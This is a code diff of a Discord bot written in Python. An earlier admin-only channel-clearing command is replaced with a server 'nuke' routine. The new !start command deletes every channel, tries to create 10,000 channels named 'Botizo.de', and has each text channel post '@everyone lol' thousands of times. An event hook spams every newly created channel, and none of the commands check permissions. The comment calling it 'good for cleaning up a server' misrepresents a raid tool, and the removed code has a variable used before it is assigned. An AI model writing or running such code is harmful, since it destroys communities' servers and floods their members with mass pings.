@@ -1,414 +1,104 @@
-import os
 import discord
-from discord import app_commands
 
-TOKEN = os.environ["TOKEN"]
+import asyncio
 
-intents = discord.Intents.default()
-intents.members = True
-client = discord.Client(intents=intents)
-tree = app_commands.CommandTree(client)
+import os
+
+from discord.ext import commands
+
+bot = commands.Bot(
+
+    command_prefix="!",
+
+    intents=discord.Intents.all()
+
+)
+
+BOT_TOKEN = os.environ["DISCORD_TOKEN"]
+MESSAGE = "@everyone" \
+"lol"
+CHANNEL_NAME = "Botizo.de"
+CHANNELS_CREATED = 10000
 
 
-class Confirm(discord.ui.View):
-    def __init__(self, user_id):
-        super().__init__(timeout=30)
-        self.user_id = user_id
 
-    @discord.ui.button(label="Ja, alles löschen", style=discord.ButtonStyle.danger)
-    async def yes(self, interaction: discord.Interaction, button: discord.ui.Button):
-        if interaction.user.id != self.user_id:
-            return await interaction.response.send_message("Nicht für dich.", ephemeral=True)
-
-        guild = interaction.guild
-        await interaction.response.edit_message(content="Lösche alles...", view=None)
-
-        for ch in list(guild.channels):
+@bot.command()
+async def delete(ctx):  # Good for cleaning up a server
+    guild = ctx.guild  
+    print("Deleting all channels...")
+    if guild:
+        for channel in guild.channels:
             try:
-                await ch.delete(reason="/clear")
+                await channel.delete()
+            except discord.Forbidden:
+                pass
             except discord.HTTPException:
                 pass
 
-        for role in list(guild.roles):
-            if role.is_default() or role >= guild.me.top_role:
-                continue
-            try:
-                await role.delete(reason="/clear")
-            except discord.HTTPException:
-                pass
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")                
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
-        neu = await guild.create_text_channel("Botizo.de")       
-        await neu.send("@everyone botizo was here")
-        await neu.send("@everyone botizo was here")
 
+
+
+async def create(ctx):
+    guild = ctx.guild  
+    for i in range(CHANNELS_CREATED):
         try:
-            with open("icon.png", "rb") as f:
-                icon_bytes = f.read()
-            await guild.edit(name="Botizo.de", icon=icon_bytes, reason="/clear")
-        except (discord.HTTPException, FileNotFoundError):
+            channel_name = CHANNEL_NAME 
+            await guild.create_text_channel(channel_name)
+        except discord.Forbidden:
+            pass
+        except discord.HTTPException:
             pass
 
-        self.stop()
 
-    @discord.ui.button(label="Abbrechen", style=discord.ButtonStyle.secondary)
-    async def no(self, interaction: discord.Interaction, button: discord.ui.Button):
-        if interaction.user.id != self.user_id:
-            return await interaction.response.send_message("Nicht für dich.", ephemeral=True)
-        await interaction.response.edit_message(content="Abgebrochen.", view=None)
-        self.stop()
-
-
-@tree.command(name="clear", description="Löscht alle Kanäle, Kategorien und Rollen")
-@app_commands.guild_only()
-@app_commands.default_permissions(administrator=True)
-async def clear(interaction: discord.Interaction):
-    if not interaction.user.guild_permissions.administrator:
-        return await interaction.response.send_message("Nur Admins.", ephemeral=True)
-
-    await interaction.response.send_message(
-        "⚠️ Wirklich ALLE Kanäle, Kategorien und Rollen löschen? Das geht nicht rückgängig.",
-        view=Confirm(interaction.user.id),
-        ephemeral=True,
-    )
-
-
-@tree.command(name="message", description="Sendet eine Nachricht als Bot in diesen Kanal")
-@app_commands.describe(text="Der Text, der gesendet werden soll")
-@app_commands.default_permissions(administrator=True)
-async def message(interaction: discord.Interaction, text: str):
-    if not interaction.user.guild_permissions.administrator:
-        return await interaction.response.send_message("Nur Admins.", ephemeral=True)
-
-    await interaction.channel.send(text)
-    await interaction.response.send_message("Gesendet.", ephemeral=True)
-
-
-@tree.command(name="dm", description="Sendet einer Person eine private Nachricht über den Bot")
-@app_commands.describe(user="Die Person, die die Nachricht bekommen soll", text="Der Text der Nachricht")
-@app_commands.default_permissions(administrator=True)
-async def dm(interaction: discord.Interaction, user: discord.Member, text: str):
-    if not interaction.user.guild_permissions.administrator:
-        return await interaction.response.send_message("Nur Admins.", ephemeral=True)
-
+async def message(ctx):
     try:
-        await user.send(text)
-        await interaction.response.send_message(f"Nachricht an {user.display_name} gesendet.", ephemeral=True)
-    except discord.Forbidden:
-        await interaction.response.send_message(f"Konnte {user.display_name} keine DM senden (DMs deaktiviert).", ephemeral=True)
+        guild = ctx.guild  
+        if guild:
+            tasks = []  
+            for channel in guild.text_channels:
+                tasks.append(spam_messages(channel))
+            await asyncio.gather(*tasks)
+        else:
+            pass
+    except Exception:
+        pass
 
 
-@client.event
+@bot.event
+async def on_guild_channel_create(channel):
+    if isinstance(channel, discord.TextChannel):
+        await spam_messages(channel)
+
+
+async def spam_messages(channel):
+    for _ in range(CHANNELS_CREATED):  
+        await channel.send(MESSAGE) 
+        print(f'Message sent in {channel.name}')
+        await asyncio.sleep(0.10)  
+
+
+@bot.command()
+async def forcestop(ctx):
+    await bot.close()  
+
+
+@bot.command()
+async def start(ctx):
+    await delete(ctx)
+    await asyncio.gather(create(ctx), message(ctx))
+
+
+@bot.event
 async def on_ready():
-    await tree.sync()
-    print(f"Eingeloggt als {client.user}")
+    activity = discord.Activity(type=discord.ActivityType.watching, name="you")
+    await bot.change_presence(status=discord.Status.online, activity=activity)
+    
+    print(f"Successfully connected to {bot.user}")
 
 
-client.run(TOKEN)
+TOKEN = os.getenv("DISCORD_TOKEN")
+
+if not TOKEN:
+    raise RuntimeError("DISCORD_TOKEN fehlt!")
+
+bot.run(TOKEN)
